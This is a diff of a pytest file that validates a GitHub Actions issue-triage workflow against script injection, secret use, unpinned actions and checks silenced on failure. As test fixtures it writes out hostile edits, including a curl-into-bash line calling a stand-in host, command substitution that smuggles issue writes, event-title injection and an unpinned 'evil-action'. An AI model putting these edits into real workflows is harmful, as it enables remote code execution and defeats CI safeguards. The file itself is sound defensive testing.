@@ -2,44 +2,67 @@
 
 No network, no GitHub: this parses the workflow with PyYAML (the bare key `on` reads
 as the boolean True there, as tests/unit/test_change_scope_wiring.py notes) and reads
-its text, `.github/workflows/nightly.yml`'s cron, and `.github/workflows/ci.yml`'s
-`uses:` lines. `workflow_problems` returns every problem it finds; the real file must
-give none, and each broken variant below must give the problem named.
+its text, `.github/workflows/nightly.yml`'s cron, and `.github/workflows/ci.yml`
+(parsed, and its `uses:` lines as text for their version comments).
+`workflow_problems` returns every problem it finds; the real file must give none, each
+broken variant below must give the problem named, and each honest variant none.
 
 What it requires:
 
-- Triggers: exactly `schedule`, `issues`, and `workflow_dispatch`, so the workflow
-  never runs on a pull request or a push and can never report a pull request check.
-  `issues` takes exactly the types `labeled`, `unlabeled`, and `reopened` (not
-  `opened`: see the workflow's header). `schedule` is one daily cron entry (`M H * *
-  *`, both plain numbers) whose minute is not a multiple of 5 and whose time is at
-  least 60 minutes, around the clock, from every cron time in nightly.yml.
+- Triggers: exactly `schedule`, `issues`, `label`, and `workflow_dispatch`, so the
+  workflow never runs on a pull request or a push and can never report a pull request
+  check. `issues` takes exactly the types `labeled`, `unlabeled`, and `reopened` (not
+  `opened`: see the workflow's header), and `label` exactly `edited` and `deleted`.
+  `schedule` is one daily cron entry (`M H * * *`, both plain numbers) whose minute is
+  not a multiple of 5 and whose time is at least 60 minutes, around the clock, from
+  every cron time in nightly.yml.
+- Concurrency: the group is exactly `issue-triage-${{ github.event_name }}`, so an
+  issue or label event never cancels a scheduled or hand-started run.
 - Permissions: the top-level `permissions` is `{}`, and every job's is exactly
-  `contents: read` and `issues: read`; the text holds no `secrets.`, so no token
-  other than the job's read-only one can be handed to a step.
-- Every `run:` holds no `${{` (so no `github.event` field, or any other expression,
-  is pasted into a shell line) and, named separately, no `github.event`.
-- Every `gh` command word in a `run:` is followed by `issue list`, so the job can
-  only list issues. Exactly one step runs it, with `--state open`,
-  `--json number,title,labels`, `--limit "$ISSUE_LIMIT"`, and `>` to a file; exactly
-  one step runs `python3 -I scripts/check_bug_priority_labels.py` with
-  `--limit "$ISSUE_LIMIT"` and that same file; the script exists; and the job's
-  `env` sets `ISSUE_LIMIT` to a whole number of at least 500.
-- Every job has `runs-on: ubuntu-latest` and an integer `timeout-minutes`; the
-  workflow has a `concurrency` group.
-- Every `uses:` line pins its action by a 40-character commit SHA with a `# v...`
-  comment, the same reference ci.yml uses for that action.
+  `contents: read` and `issues: read`.
+- Nothing can turn the check off or green on failure: no `continue-on-error`,
+  `shell`, or `defaults` key on the workflow, a job, or a step; no `if:` on a job, on
+  the listing step, or on the check step; no workflow-level `env`; the job's `env` is
+  exactly `ISSUE_LIMIT`, a whole number of at least 500; the listing step's `env` is
+  exactly `GH_TOKEN: ${{ github.token }}` and no other step has an `env`.
+- Untrusted event text never reaches the job: in the whole text and in every parsed
+  key and value, `github.event` followed by anything but `_name`, and `github[`, are
+  refused; every `${{ }}` expression in a parsed key or value is exactly
+  `github.event_name` or `github.token`; `secrets.` and `secrets[` appear nowhere.
+- The steps: each `uses` step is `actions/checkout` with `with` exactly
+  `persist-credentials: false`; each `run` step holds exactly ONE simple command (no
+  `;`, `&&`, `||`, `|`, `&`, and no second line once backslash continuations are
+  joined) and no `$(`, backtick, `<(`, or `>(`; that command is `sleep <seconds>`, the
+  listing, or the check, and nothing else. Exactly one listing,
+  `gh issue list` with `--repo "$GITHUB_REPOSITORY"`, `--state open`,
+  `--json number,title,labels`, and `--limit "$ISSUE_LIMIT"` (each given once, as
+  `--opt value` or `--opt=value`) and its output redirected to a file; then exactly one
+  check, `python3 -I scripts/check_bug_priority_labels.py` with
+  `--limit "$ISSUE_LIMIT"` and that same file as its last word; the script exists.
+  A shell line `shlex` cannot split is a problem, not a crash.
+- Every job has `runs-on: ubuntu-latest` and an integer `timeout-minutes`.
+- Pins: every `uses`, at step level and at job level (a reusable workflow), read from
+  the parsed YAML, is `<action>@<40-character commit SHA>` that ci.yml also uses for
+  that action; the `uses:` lines read as text carry the same `# v...` comment as
+  ci.yml's, and their count equals the parsed count (so a flow-style step such as
+  `- {uses: x@main}`, which the line pattern cannot read, is refused).
 
 Limits:
 
 - Text and YAML only: GitHub's evaluation is not modelled. Whether the cron is daily
-  is judged by its last three fields being `*`; the shell lines are split with
-  `shlex` and a word is matched exactly, so a `gh` reached through a variable, an
-  alias, or a script file, and a `${{` hidden in a composite action, are not seen.
+  is judged by its last three fields being `*`. A shell word is matched exactly after
+  `shlex` splitting (POSIX rules, `#` comments), not as bash would expand it: a
+  variable that holds a command or an option is not resolved, so a value set outside
+  the step (the runner's environment, an action's output) is not seen.
+- The expression allowlist reads `${{ }}` in parsed strings; a bare `if:` condition is
+  read only by the `github.event` and `secrets` scans and by the rule that the listing
+  and check steps carry none.
+- What `actions/checkout` and gh do is trusted, and a later change to ci.yml's pin is
+  what this file must follow.
 - The repository's ruleset is not read: that no required check names this job is a
   setting outside the tree (the triggers make it never report on a pull request).
-- The wait before reading on an issue event and the `cancel-in-progress` choice are
-  not pinned; the script's behavior is tests/unit/test_check_bug_priority_labels.py's.
+- The wait before reading and `cancel-in-progress` are not pinned; the script's
+  behavior is tests/unit/test_check_bug_priority_labels.py's.
 """
 
 from __future__ import annotations
@@ -59,15 +82,31 @@ NIGHTLY = WORKFLOWS / "nightly.yml"
 CI = WORKFLOWS / "ci.yml"
 SCRIPT = "scripts/check_bug_priority_labels.py"
 
-TRIGGERS = {"schedule", "issues", "workflow_dispatch"}
+TRIGGERS = {"schedule", "issues", "label", "workflow_dispatch"}
 ISSUE_TYPES = {"labeled", "unlabeled", "reopened"}
+LABEL_TYPES = {"edited", "deleted"}
+CONCURRENCY_GROUP = "issue-triage-${{ github.event_name }}"
 JOB_PERMISSIONS = {"contents": "read", "issues": "read"}
+LISTING_ENV = {"GH_TOKEN": "${{ github.token }}"}
+CHECKOUT_WITH = {"persist-credentials": False}
+ALLOWED_EXPRESSIONS = {"github.event_name", "github.token"}
+FORBIDDEN_KEYS = ("continue-on-error", "shell", "defaults")
+SUBSTITUTIONS = ("$(", "`", "<(", ">(")
 LIMIT_VARIABLE = "$ISSUE_LIMIT"
 MIN_LIMIT = 500
 MIN_GAP_MINUTES = 60
+LISTING_OPTIONS = (
+    ("--repo", "$GITHUB_REPOSITORY"),
+    ("--state", "open"),
+    ("--json", "number,title,labels"),
+    ("--limit", LIMIT_VARIABLE),
+)
 
 _USES = re.compile(r"^\s*(?:-\s+)?uses:\s*(\S+?)@(\S+)(?:\s+#\s*(\S.*))?$")
 _SHA = re.compile(r"[0-9a-f]{40}")
+_EVENT = re.compile(r"github\s*\.\s*event(?!_name\b)|github\s*\[")
+_SECRET = re.compile(r"secrets\s*[.\[]")
+_EXPRESSION = re.compile(r"\$\{\{(.*?)\}\}", re.S)
 
 
 def _triggers(workflow: dict):
@@ -93,32 +132,49 @@ def _crons(workflow: dict) -> list[str]:
     return [str(entry.get("cron")) for entry in schedule if isinstance(entry, dict)]
 
 
-def _uses_lines(text: str) -> dict[str, list[tuple[str, str | None]]]:
-    """action to [(ref, comment)] for every `uses:` line of a workflow's text."""
-    found: dict[str, list[tuple[str, str | None]]] = {}
-    for line in text.splitlines():
-        match = _USES.match(line)
-        if match:
-            found.setdefault(match.group(1), []).append((match.group(2), match.group(3)))
-    return found
+def _strings(node):
+    """Every string key and value in a parsed YAML tree."""
+    if isinstance(node, str):
+        yield node
+    elif isinstance(node, dict):
+        for key, value in node.items():
+            yield from _strings(key)
+            yield from _strings(value)
+    elif isinstance(node, list):
+        for item in node:
+            yield from _strings(item)
 
 
-def _runs(workflow: dict) -> list[tuple[str, str]]:
-    """(job/step label, run text) for every step that has a `run:`."""
+def _parsed_uses(workflow: dict) -> list[tuple[str, str]]:
+    """(label, uses) for every job-level and step-level `uses` of a parsed workflow."""
     found = []
     for job_name, job in (workflow.get("jobs") or {}).items():
+        if not isinstance(job, dict):
+            continue
+        if "uses" in job:
+            found.append((f"job {job_name}", str(job["uses"])))
         for index, step in enumerate(job.get("steps") or []):
-            if "run" in step:
-                found.append(
-                    (f"{job_name} step {index} ({step.get('name', '')})", str(step["run"]))
-                )
+            if isinstance(step, dict) and "uses" in step:
+                found.append((f"job {job_name} step {index}", str(step["uses"])))
     return found
 
 
-def _commands(run: str) -> list[list[str]]:
-    """The words of each simple command in `run`, split at `;`, `&&`, `||`, `|`, newlines."""
+def _uses_comments(text: str) -> list[tuple[str, str, str | None]]:
+    """(action, ref, comment) for every `uses:` line of a workflow's text."""
+    return [
+        (match.group(1), match.group(2), match.group(3))
+        for match in map(_USES.match, text.splitlines())
+        if match
+    ]
+
+
+def split_commands(run: str) -> list[list[str]]:
+    """The words of each simple command in `run`: backslash continuations joined, then
+    split at newlines and at `;`, `&&`, `||`, `|`, and `&`, each separator kept as an
+    entry of its own (so `a || true` is three entries). Raises ValueError (from shlex)
+    on a line it cannot split, such as an unclosed quote."""
     commands = []
-    for line in run.splitlines():
+    for line in re.sub(r"\\\n", "", run).splitlines():
         lexer = shlex.shlex(line, posix=True, punctuation_chars=";&|")
         lexer.whitespace_split = True
         lexer.commenters = "#"
@@ -127,6 +183,7 @@ def _commands(run: str) -> list[list[str]]:
             if token and set(token) <= set(";&|"):
                 if words:
                     commands.append(words)
+                commands.append([token])
                 words = []
             else:
                 words.append(token)
@@ -135,23 +192,37 @@ def _commands(run: str) -> list[list[str]]:
     return commands
 
 
-def _option(words: list[str], name: str) -> str | None:
-    for index, word in enumerate(words[:-1]):
-        if word == name:
-            return words[index + 1]
-    return None
+def option_values(words: list[str], name: str) -> list[str]:
+    """Every value given for `name`, as `name value` or `name=value`."""
+    values = []
+    for index, word in enumerate(words):
+        if word == name and index + 1 < len(words):
+            values.append(words[index + 1])
+        elif word.startswith(name + "="):
+            values.append(word[len(name) + 1 :])
+    return values
 
 
-def _redirect_target(words: list[str]) -> str | None:
-    for index, word in enumerate(words[:-1]):
-        if word == ">":
-            return words[index + 1]
-    return None
+def _redirect_targets(words: list[str]) -> list[str]:
+    targets = []
+    for index, word in enumerate(words):
+        if word == ">" and index + 1 < len(words):
+            targets.append(words[index + 1])
+        elif word.startswith(">") and len(word) > 1 and not word.startswith(">>"):
+            targets.append(word[1:])
+    return targets
+
+
+def _forbidden_keys(where: str, mapping) -> list[str]:
+    if not isinstance(mapping, dict):
+        return []
+    return [f"{where} sets `{key}`" for key in FORBIDDEN_KEYS if key in mapping]
 
 
 def workflow_problems(workflow: dict, text: str, nightly: dict, ci_text: str) -> list[str]:
     problems: list[str] = []
 
+    # Triggers and schedule.
     triggers = _triggers(workflow)
     if not isinstance(triggers, dict) or set(triggers) != TRIGGERS:
         problems.append(
@@ -159,9 +230,10 @@ def workflow_problems(workflow: dict, text: str, nightly: dict, ci_text: str) ->
             f"expected exactly {sorted(TRIGGERS)}"
         )
         triggers = triggers if isinstance(triggers, dict) else {}
-    types = (triggers.get("issues") or {}).get("types") if "issues" in triggers else None
-    if not isinstance(types, list) or set(types) != ISSUE_TYPES or len(types) != len(ISSUE_TYPES):
-        problems.append(f"issues types are {types!r}, expected exactly {sorted(ISSUE_TYPES)}")
+    for event, wanted in (("issues", ISSUE_TYPES), ("label", LABEL_TYPES)):
+        types = (triggers.get(event) or {}).get("types") if event in triggers else None
+        if not isinstance(types, list) or set(types) != wanted or len(types) != len(wanted):
+            problems.append(f"{event} types are {types!r}, expected exactly {sorted(wanted)}")
 
     crons = _crons(workflow)
     nightly_times = [m for m in (_cron_minutes(c) for c in _crons(nightly)) if m is not None]
@@ -181,8 +253,16 @@ def workflow_problems(workflow: dict, text: str, nightly: dict, ci_text: str) ->
             if gap < MIN_GAP_MINUTES:
                 problems.append(f"cron {cron!r} runs {gap} minutes from the nightly's")
 
+    group = (workflow.get("concurrency") or {}).get("group")
+    if group != CONCURRENCY_GROUP:
+        problems.append(f"the concurrency group is {group!r}, expected {CONCURRENCY_GROUP!r}")
+
+    # Permissions, and the keys that could turn the check off.
     if workflow.get("permissions") != {}:
         problems.append(f"top-level permissions are {workflow.get('permissions')!r}, expected {{}}")
+    problems += _forbidden_keys("the workflow", workflow)
+    if "env" in workflow:
+        problems.append("the workflow sets a workflow-level env")
     jobs = workflow.get("jobs") or {}
     if not jobs:
         problems.append("the workflow has no job")
@@ -197,34 +277,80 @@ def workflow_problems(workflow: dict, text: str, nightly: dict, ci_text: str) ->
         timeout = job.get("timeout-minutes")
         if isinstance(timeout, bool) or not isinstance(timeout, int):
             problems.append(f"job {job_name} has no integer timeout-minutes")
-    if "secrets." in text:
+        problems += _forbidden_keys(f"job {job_name}", job)
+        if "if" in job:
+            problems.append(f"job {job_name} has an `if:`")
+        env = job.get("env") or {}
+        limit = str(env.get(LIMIT_VARIABLE[1:], ""))
+        if set(env) != {LIMIT_VARIABLE[1:]} or not limit.isdigit() or int(limit) < MIN_LIMIT:
+            problems.append(
+                f"job {job_name} env is {env!r}, expected exactly {LIMIT_VARIABLE[1:]} set "
+                f"to a whole number of at least {MIN_LIMIT}"
+            )
+
+    # Untrusted event text, expressions, and secrets.
+    strings = list(_strings(workflow))
+    if any(_EVENT.search(item) for item in [text, *strings]):
+        problems.append("the workflow reads a github.event field (only github.event_name may)")
+    for item in strings:
+        for expression in _EXPRESSION.findall(item):
+            if expression.strip() not in ALLOWED_EXPRESSIONS:
+                problems.append(f"expression ${{{{{expression}}}}} is not allowed")
+    if any(_SECRET.search(item) for item in [text, *strings]):
         problems.append("the workflow names a secret")
-    if not (workflow.get("concurrency") or {}).get("group"):
-        problems.append("the workflow has no concurrency group")
 
-    runs = _runs(workflow)
-    for label, run in runs:
-        if "${{" in run:
-            problems.append(f"{label}: run holds a ${{{{ }}}} expression")
-        if "github.event" in run:
-            problems.append(f"{label}: run holds github.event")
-        for words in _commands(run):
-            for index, word in enumerate(words):
-                if word == "gh" and words[index + 1 : index + 3] != ["issue", "list"]:
-                    problems.append(f"{label}: runs gh other than `gh issue list`: {words}")
+    # The steps.
+    listings: list[tuple[str, list[str]]] = []
+    checks: list[tuple[str, list[str]]] = []
+    for job_name, job in jobs.items():
+        for index, step in enumerate(job.get("steps") or []):
+            label = f"job {job_name} step {index} ({step.get('name', '')})"
+            problems += _forbidden_keys(label, step)
+            if "uses" in step:
+                if not str(step["uses"]).startswith("actions/checkout@"):
+                    problems.append(f"{label}: uses {step['uses']!r}, only actions/checkout")
+                if step.get("with") != CHECKOUT_WITH:
+                    problems.append(f"{label}: with is {step.get('with')!r}, not {CHECKOUT_WITH}")
+                if "run" in step:
+                    problems.append(f"{label}: has both uses and run")
+                continue
+            if "run" not in step:
+                problems.append(f"{label}: has neither uses nor run")
+                continue
+            run = str(step["run"])
+            for token in SUBSTITUTIONS:
+                if token in run:
+                    problems.append(f"{label}: run holds {token!r}")
+            try:
+                commands = split_commands(run)
+            except ValueError as exc:
+                problems.append(f"{label}: run cannot be split ({exc})")
+                continue
+            for words in commands:
+                for at, word in enumerate(words):
+                    if word == "gh" and words[at + 1 : at + 3] != ["issue", "list"]:
+                        problems.append(f"{label}: runs gh other than `gh issue list`: {words}")
+            if len(commands) != 1:
+                problems.append(f"{label}: run holds {len(commands)} commands, expected 1")
+                continue
+            words = commands[0]
+            kind = None
+            if words[:3] == ["gh", "issue", "list"]:
+                kind = "listing"
+                listings.append((label, words))
+            elif words[:3] == ["python3", "-I", SCRIPT]:
+                kind = "check"
+                checks.append((label, words))
+            elif not (len(words) == 2 and words[0] == "sleep" and words[1].isdigit()):
+                problems.append(f"{label}: runs {words}, not sleep, the listing, or the check")
+            if kind is not None and "if" in step:
+                problems.append(f"{label}: the {kind} step has an `if:`")
+            env = step.get("env")
+            if kind == "listing" and env != LISTING_ENV:
+                problems.append(f"{label}: env is {env!r}, expected {LISTING_ENV}")
+            if kind != "listing" and env is not None:
+                problems.append(f"{label}: sets an env")
 
-    listings = [
-        (label, words)
-        for label, run in runs
-        for words in _commands(run)
-        if words[:3] == ["gh", "issue", "list"]
-    ]
-    checks = [
-        (label, words)
-        for label, run in runs
-        for words in _commands(run)
-        if words[:3] == ["python3", "-I", SCRIPT]
-    ]
     if len(listings) != 1:
         problems.append(f"{len(listings)} steps run `gh issue list`, expected 1")
     if len(checks) != 1:
@@ -233,36 +359,50 @@ def workflow_problems(workflow: dict, text: str, nightly: dict, ci_text: str) ->
         problems.append(f"{SCRIPT} does not exist")
     listing_file = None
     for label, words in listings:
-        for option, wanted in (
-            ("--state", "open"),
-            ("--json", "number,title,labels"),
-            ("--limit", LIMIT_VARIABLE),
-        ):
-            if _option(words, option) != wanted:
-                problems.append(f"{label}: {option} is {_option(words, option)!r}, not {wanted!r}")
-        listing_file = _redirect_target(words)
-        if listing_file is None:
-            problems.append(f"{label}: the listing is not written to a file with `>`")
+        for option, wanted in LISTING_OPTIONS:
+            values = option_values(words, option)
+            if values != [wanted]:
+                problems.append(f"{label}: {option} is {values!r}, expected [{wanted!r}]")
+        targets = _redirect_targets(words)
+        if len(targets) != 1:
+            problems.append(f"{label}: the listing is not written to one file with `>`")
+        else:
+            listing_file = targets[0]
     for label, words in checks:
-        if _option(words, "--limit") != LIMIT_VARIABLE:
+        if option_values(words, "--limit") != [LIMIT_VARIABLE]:
             problems.append(f"{label}: the script's --limit is not {LIMIT_VARIABLE!r}")
         if listing_file is not None and words[-1] != listing_file:
             problems.append(f"{label}: the script reads {words[-1]!r}, not {listing_file!r}")
-    for job_name, job in jobs.items():
-        limit = str((job.get("env") or {}).get(LIMIT_VARIABLE[1:], ""))
-        if not limit.isdigit() or int(limit) < MIN_LIMIT:
-            problems.append(
-                f"job {job_name} sets {LIMIT_VARIABLE[1:]} to {limit!r}, "
-                f"expected a whole number of at least {MIN_LIMIT}"
-            )
+    if listings and checks:
+        all_steps = [step for job in jobs.values() for step in job.get("steps") or []]
+        names = [str(step.get("name", "")) for step in all_steps]
+        listing_at = next(
+            i for i, s in enumerate(all_steps) if "gh issue list" in str(s.get("run"))
+        )
+        check_at = next(i for i, s in enumerate(all_steps) if SCRIPT in str(s.get("run")))
+        if listing_at > check_at:
+            problems.append(f"the check runs before the listing: {names}")
 
-    ci_uses = _uses_lines(ci_text)
-    for action, refs in _uses_lines(text).items():
-        for ref, comment in refs:
-            if not _SHA.fullmatch(ref) or not (comment or "").startswith("v"):
-                problems.append(f"{action}@{ref} is not pinned by SHA with a `# v...` comment")
-            if (ref, comment) not in ci_uses.get(action, []):
-                problems.append(f"{action}@{ref} # {comment} is not ci.yml's pin for {action}")
+    # Pins.
+    ci = yaml.safe_load(ci_text)
+    ci_refs = {uses for _label, uses in _parsed_uses(ci)}
+    ci_comments = {(action, ref): comment for action, ref, comment in _uses_comments(ci_text)}
+    parsed = _parsed_uses(workflow)
+    for label, uses in parsed:
+        action, _, ref = uses.partition("@")
+        if not _SHA.fullmatch(ref):
+            problems.append(f"{label}: {uses} is not pinned by a commit SHA")
+        if uses not in ci_refs:
+            problems.append(f"{label}: {uses} is not ci.yml's pin for {action}")
+    lines = _uses_comments(text)
+    if len(lines) != len(parsed):
+        problems.append(
+            f"{len(parsed)} uses in the parsed workflow but {len(lines)} `uses:` lines "
+            "(a flow-style or otherwise unreadable step)"
+        )
+    for action, ref, comment in lines:
+        if not (comment or "").startswith("v") or ci_comments.get((action, ref)) != comment:
+            problems.append(f"{action}@{ref} # {comment} does not carry ci.yml's `# v...` comment")
     return problems
 
 
@@ -283,13 +423,39 @@ def test_the_issue_triage_workflow_is_wired_as_pinned():
 # --- Each broken variant is refused ------------------------------------------------
 
 
-def _broken(edit):
+def _edited(edit):
+    """The problems of the real workflow after `edit`, which changes the parsed copy in
+    place or returns new text (parsed again, so the text and the tree agree)."""
     workflow, text, nightly, ci_text = _real()
     workflow = copy.deepcopy(workflow)
     result = edit(workflow, text)
     if isinstance(result, str):
+        assert result != text, "the edit changed nothing"
         text = result
+        workflow = yaml.safe_load(text)
     return workflow_problems(workflow, text, nightly, ci_text)
+
+
+def _text(old: str, new: str):
+    """An edit that replaces `old`, which must occur exactly once, with `new`."""
+
+    def edit(_workflow, text):
+        assert text.count(old) == 1, old
+        return text.replace(old, new)
+
+    return edit
+
+
+LISTING_RUN = (
+    'run: gh issue list --repo "$GITHUB_REPOSITORY" --state open --limit "$ISSUE_LIMIT" '
+    '--json number,title,labels > "$RUNNER_TEMP/open-issues.json"'
+)
+CHECK_RUN = (
+    'run: python3 -I scripts/check_bug_priority_labels.py --limit "$ISSUE_LIMIT" '
+    '"$RUNNER_TEMP/open-issues.json"'
+)
+CHECK_NAME = "      - name: Check the bug priority labels\n"
+LISTING_NAME = "      - name: List the open issues\n"
 
 
 def _job(workflow: dict) -> dict:
@@ -328,6 +494,11 @@ BROKEN = {
         "issues types are",
     ),
     "every issue event": (lambda w, t: _triggers(w).__setitem__("issues", None), "issues types"),
+    "no label trigger": (lambda w, t: _triggers(w).pop("label"), "triggers are"),
+    "label created type": (
+        lambda w, t: _triggers(w)["label"]["types"].append("created"),
+        "label types are",
+    ),
     "cron on the hour": (
         lambda w, t: _triggers(w)["schedule"][0].__setitem__("cron", "0 15 * * *"),
         "multiple of 5",
@@ -364,6 +535,132 @@ BROKEN = {
     "a secret": (
         lambda w, t: t.replace("${{ github.token }}", "${{ secrets.HERD_PAT }}"),
         "names a secret",
+    ),
+    "a secret by index": (
+        _text("${{ github.token }}", "${{ secrets['HERD_PAT'] }}"),
+        "names a secret",
+    ),
+    "event title through env": (
+        _text(
+            "          GH_TOKEN: ${{ github.token }}\n",
+            "          GH_TOKEN: ${{ github.token }}\n"
+            "          TITLE: ${{ github.event.issue.title }}\n",
+        ),
+        "github.event field",
+    ),
+    "event through github index": (
+        _text("${{ github.token }}", "${{ github['event']['issue']['title'] }}"),
+        "github.event field",
+    ),
+    "script or true": (_text(CHECK_RUN, CHECK_RUN + " || true"), "commands, expected 1"),
+    "listing or true": (_text(LISTING_RUN, LISTING_RUN + " || true"), "commands, expected 1"),
+    "listing or an empty list": (
+        _text(LISTING_RUN, LISTING_RUN + " || echo '[]' > \"$RUNNER_TEMP/open-issues.json\""),
+        "commands, expected 1",
+    ),
+    "listing then a second command": (_text(LISTING_RUN, LISTING_RUN + "; true"), "expected 1"),
+    "check in the background": (_text(CHECK_RUN, CHECK_RUN + " &"), "commands, expected 1"),
+    "check on two lines": (
+        _text(CHECK_RUN, CHECK_RUN.replace("run: ", "run: |\n          true\n          ")),
+        "commands, expected 1",
+    ),
+    "gh write through command substitution": (
+        _text(
+            CHECK_RUN, CHECK_RUN.replace("run: ", "run: echo $(gh issue edit 1 --add-label P0) ")
+        ),
+        "run holds '$('",
+    ),
+    "gh write through backticks": (
+        _text(CHECK_RUN, CHECK_RUN + " `gh issue edit 1 --add-label P0`"),
+        "run holds '`'",
+    ),
+    "continue-on-error on the check step": (
+        _text(CHECK_NAME, CHECK_NAME + "        continue-on-error: true\n"),
+        "sets `continue-on-error`",
+    ),
+    "continue-on-error on the job": (
+        _text("    timeout-minutes: 5\n", "    timeout-minutes: 5\n    continue-on-error: true\n"),
+        "sets `continue-on-error`",
+    ),
+    "shell override on the check step": (
+        _text(CHECK_NAME, CHECK_NAME + "        shell: sh -c 'exit 0' {0}\n"),
+        "sets `shell`",
+    ),
+    "defaults on the workflow": (
+        _text("permissions: {}\n", "permissions: {}\n\ndefaults:\n  run:\n    shell: sh\n"),
+        "sets `defaults`",
+    ),
+    "if on the check step": (
+        _text(CHECK_NAME, CHECK_NAME + "        if: github.event_name == 'schedule'\n"),
+        "check step has an `if:`",
+    ),
+    "if on the listing step": (
+        _text(LISTING_NAME, LISTING_NAME + "        if: false\n"),
+        "listing step has an `if:`",
+    ),
+    "if on the job": (
+        _text("    timeout-minutes: 5\n", "    timeout-minutes: 5\n    if: false\n"),
+        "has an `if:`",
+    ),
+    "limit overridden on the listing step": (
+        _text(
+            "          GH_TOKEN: ${{ github.token }}\n",
+            "          GH_TOKEN: ${{ github.token }}\n          ISSUE_LIMIT: 10\n",
+        ),
+        "env is",
+    ),
+    "env on the check step": (
+        _text(CHECK_NAME, CHECK_NAME + "        env:\n          GITHUB_REPOSITORY: a/b\n"),
+        "sets an env",
+    ),
+    "workflow-level env": (
+        _text("permissions: {}\n", "permissions: {}\n\nenv:\n  ISSUE_LIMIT: 10\n"),
+        "workflow-level env",
+    ),
+    "another repository": (
+        _text('--repo "$GITHUB_REPOSITORY"', "--repo someone/else"),
+        "--repo is",
+    ),
+    "state given twice": (_text("--state open", "--state open --state all"), "--state is"),
+    "a step that rewrites the script": (
+        _text(CHECK_NAME, "      - run: cp /dev/null " + SCRIPT + "\n\n" + CHECK_NAME),
+        "not sleep, the listing, or the check",
+    ),
+    "curl into bash in the wait step": (
+        _text("run: sleep 60", "run: curl -s https://example.invalid/x | bash"),
+        "commands, expected 1",
+    ),
+    "check before the listing": (
+        lambda w, t: _job(w)["steps"].reverse(),
+        "the check runs before the listing",
+    ),
+    "unsplittable shell line": (
+        _text(CHECK_RUN, CHECK_RUN + " 'unclosed"),
+        "cannot be split",
+    ),
+    "concurrency by ref": (
+        _text("issue-triage-${{ github.event_name }}", "issue-triage-${{ github.ref }}"),
+        "concurrency group is",
+    ),
+    "flow-style unpinned action": (
+        _text(
+            "      - name: Let a burst",
+            "      - {uses: someone/evil-action@main}\n      - name: Let a burst",
+        ),
+        "unreadable step",
+    ),
+    "checkout with another ref": (
+        _text(
+            "          persist-credentials: false\n",
+            "          persist-credentials: false\n          ref: v0.1.0\n",
+        ),
+        "with is",
+    ),
+    "a reusable workflow job": (
+        lambda w, t: w["jobs"].__setitem__(
+            "other", {"uses": "someone/repo/.github/workflows/x.yml@main"}
+        ),
+        "not pinned by a commit SHA",
     ),
     "event title in run": (
         lambda w, t: _step(w, "gh issue list").__setitem__(
@@ -429,7 +726,7 @@ BROKEN = {
     "no concurrency": (lambda w, t: w.pop("concurrency"), "concurrency group"),
     "checkout by tag": (
         lambda w, t: re.sub(r"actions/checkout@[0-9a-f]{40} # v\S+", "actions/checkout@v7", t),
-        "not pinned by SHA",
+        "not pinned by a commit SHA",
     ),
     "checkout older than ci.yml's": (
         lambda w, t: re.sub(r"(actions/checkout@)[0-9a-f]{40}", r"\g<1>" + "a" * 40, t),
@@ -441,8 +738,34 @@ BROKEN = {
 @pytest.mark.parametrize("case", list(BROKEN), ids=list(BROKEN))
 def test_a_broken_workflow_is_refused(case):
     edit, needle = BROKEN[case]
-    problems = _broken(edit)
+    problems = _edited(edit)
     assert any(needle in problem for problem in problems), problems
+
+
+HONEST = {
+    "listing continued over two lines": _text(
+        LISTING_RUN,
+        "run: |\n"
+        '          gh issue list --repo "$GITHUB_REPOSITORY" --state open \\\n'
+        '            --limit "$ISSUE_LIMIT" --json number,title,labels \\\n'
+        '            > "$RUNNER_TEMP/open-issues.json"',
+    ),
+    "options in the --opt=value form": _text(
+        '--state open --limit "$ISSUE_LIMIT" --json number,title,labels',
+        '--state=open --limit="$ISSUE_LIMIT" --json=number,title,labels',
+    ),
+    "redirect written without a space": _text(
+        '> "$RUNNER_TEMP/open-issues.json"\n', '>"$RUNNER_TEMP/open-issues.json"\n'
+    ),
+    "a comment edited": _text("# Triggers:", "# Triggers (reviewed):"),
+    "cron hour moved": _text('"37 15 * * *"', '"37 17 * * *"'),
+    "a longer wait": _text("run: sleep 60", "run: sleep 90"),
+}
+
+
+@pytest.mark.parametrize("case", list(HONEST), ids=list(HONEST))
+def test_an_honest_edit_is_accepted(case):
+    assert _edited(HONEST[case]) == []
 
 
 def test_the_cron_parser_reads_only_plain_daily_times():
